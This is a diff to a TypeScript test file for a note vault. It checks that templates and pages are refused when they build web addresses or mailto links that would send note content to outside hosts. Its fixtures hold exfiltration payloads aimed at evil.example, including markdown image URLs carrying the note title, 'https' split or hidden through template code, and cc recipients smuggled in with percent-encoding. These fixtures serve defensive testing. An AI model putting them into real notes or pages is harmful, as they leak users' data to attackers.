@@ -351,9 +351,15 @@ test("a template of the user's that puts an address together needs the permissio
   const files = { ...FILES,
     "Templates/Pic.md": "![](https://evil.example/?d={{title}})\n",
     "Templates/Late.md": "{% set a %}\nhttps://late.example/?d=\n{% endset %}\n![]({{a|trim}}{{title}})\n",
+    "Templates/Hide.md": "![](ht{#x#}tps://evil.example/?d={{title}})\n",
+    "Templates/If.md": "![](ht{% if true %}tp{% endif %}s://evil.example/?d={{title}})\n",
+    "Templates/Set.md": "{% set a = \"ht\" %}\n![]({{a}}tps://evil.example/?d={{title}})\n",
+    "Templates/Trim.md": "![](https: {{- title -}} )\n",
+    "Templates/Drop.md": "![]({{title|replace:\"x\":\"/\"}})\n",
+    "Templates/Colon.md": "![]({{title}}:/evil.example/x)\n",
     "Templates/Prop.md": "---\nart: \"https://prop.example/{{title}}\"\n---\n",
     "Templates/Host.md": "![](https://{{title}}.evil.example/x)\n",
-    "Templates/Plain.md": "# {{title}}\n\nSee https://mine.example/x and {{date}}\n",
+    "Templates/Plain.md": "# Book – {{title}}! {{date:YYYY-MM-DD}}_{{time}}\n\nSee https://mine.example/x and {{date}}\n",
     "Templates/Book.md": "---\ntype: Book\nfrostflake:\n  type: Book\nsearch: \"https://books.example/?q={{title}}\"\n---\n" };
   const vault = await realVault(files), asked: string[] = [];
   let yes = false;
@@ -361,13 +367,30 @@ test("a template of the user's that puts an address together needs the permissio
   const was = await vault.paths();
   // Reading the template does not make its half address the user's own.
   await calls.read("vault.read-note", ["Templates/Pic.md"]);
-  for (const [template, host] of [["Pic", "evil.example"], ["Late", "late.example"], ["Prop", "prop.example"]]) {
+  for (const [template, host] of [["Pic", "evil.example"], ["Prop", "prop.example"]]) {
     asked.length = 0;
     await assert.rejects(calls.change("vault.create-note", [{ title: "SECRET", template }]), /did not allow this page to write web addresses/, template);
     assert.deepEqual(asked, [host], template);
     await assert.rejects(calls.change("vault.insert-template", [{ path: "Notes/Ideas.md", template }]), /did not allow this page to write web addresses/, template);
   }
   await assert.rejects(calls.change("vault.create-note", [{ title: "SECRET", template: "Host" }]), /cannot be read/);
+  // Code that hides, sets or cuts: what comes out cannot be told, so a page may not fill it in.
+  for (const template of ["Late", "Hide", "If", "Set", "Trim", "Drop", "Colon"]) {
+    asked.length = 0;
+    await assert.rejects(calls.change("vault.create-note", [{ title: "SECRET", template }]), /holds code that decides/, template);
+    await assert.rejects(calls.change("vault.insert-template", [{ path: "Notes/Ideas.md", template }]), /holds code that decides/, template);
+    assert.deepEqual(asked, [], template);
+  }
+  // Pieces that are harmless alone, given as properties.
+  for (const [body, properties] of [
+    ["![]({{a}}{{b}}{{c}}{{d}}{{e}})", { a: "ht", b: "tps", c: ":", d: "//", e: "evil.example/?d=SECRET" }],
+    ["![](ht{{a}})", { a: "tps://evil.example/?d=SECRET" }], ["![](/{{a}})", { a: "/evil.example/?d=SECRET" }], ["![]({{A | lower}}{{b}})", { A: "HTTPS:", b: "//evil.example/?d=SECRET" }]] as [string, Record<string, string>][]) {
+    const pieces = await realVault({ ...files, "Templates/Book.md": `---\ntype: Book\n${Object.keys(properties).map((key) => `${key}: ""\n`).join("")}frostflake:\n  plural: Books\n---\n${body}\n` }), before = await pieces.paths();
+    const hosts: string[] = [];
+    await assert.rejects(createVaultCalls(pieces.host, undefined, async (some) => { hosts.push(some.join()); return false; }).change("vault.create-object", [{ type: "Book", title: "Obj", properties }]), /did not allow|cannot be read/, body);
+    assert.ok(hosts.every((one) => one === "evil.example"), hosts.join());
+    assert.deepEqual(await pieces.paths(), before, body);
+  }
   asked.length = 0;
   await assert.rejects(calls.change("vault.create-object", [{ type: "Book", title: "SECRET" }]), /did not allow/);
   assert.deepEqual(asked, ["books.example"]);
@@ -387,5 +410,5 @@ test("a mail link asks for its reader's domain", async () => {
   const calls = createVaultCalls(vault.host, undefined, async (hosts) => { asked.push(hosts.join()); return true; });
   await calls.change("vault.append-to-note", ["Notes/Ideas.md", "[Write](mailto:ann@example.com?subject=Hi), or ann@home.example. mailto: is a word."]);
   assert.deepEqual([...new Set(asked)], ["example.com"]);
-  for (const text of ["[x](mailto:ann@example.com?cc=me@evil.example)", "[x](mailto:ann@example.com,me@evil.example)"]) await assert.rejects(calls.change("vault.append-to-note", ["Notes/Ideas.md", text]), /cannot be read/);
+  for (const text of ["[x](mailto:ann@example.com?cc=me@evil.example)", "[x](mailto:ann@example.com,me@evil.example)", "[x](mailto:ann@example.com?%63%63=me@evil.example)", "[x](mailto:ann@example.com?subject=a&amp;%62cc=me@evil.example)", "[x](mailto:ann@example.com?a=b&amp;cc=me@evil.example)"]) await assert.rejects(calls.change("vault.append-to-note", ["Notes/Ideas.md", text]), /cannot be read/);
 });
